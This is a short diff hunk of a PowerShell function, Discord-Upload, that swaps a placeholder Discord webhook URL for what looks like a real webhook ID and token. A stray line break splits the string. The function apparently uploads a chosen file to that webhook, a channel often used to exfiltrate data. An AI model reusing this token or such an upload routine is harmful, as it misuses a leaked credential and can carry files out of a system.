@@ -6,7 +6,8 @@ function Discord-Upload {
     )
 
     # Replace with your Discord Webhook URL
-    $WebhookUrl = "https://discord.com/api/webhooks/YOUR_WEBHOOK_ID/YOUR_WEBHOOK_TOKEN"
+    $WebhookUrl = "https://discord.com/api/webhooks/1581798072084734022/CC55GS_ymEiqPMrDrgEc_dizvbZAnMqLoQrzkKEd-x8rOSyOGcKZ13HC3b2GhcJOfbRT
+"
 
     $fileName = Split-Path $SourceFilePath -leaf
     
